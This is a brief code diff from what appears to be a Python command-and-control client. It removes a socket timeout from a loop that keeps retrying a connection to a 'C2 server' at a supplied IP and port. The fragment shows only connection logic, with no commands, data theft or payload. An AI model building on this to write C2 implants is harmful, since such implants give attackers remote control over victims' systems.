@@ -32,7 +32,6 @@ def server(server_ip, server_port):
     socket_connection = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     while True:
         try:
-            socket_connection.settimeout(5)  # Set a timeout for the connection attempt
             socket_connection.connect((server_ip, server_port))
             print("Connected to C2 server")
             break
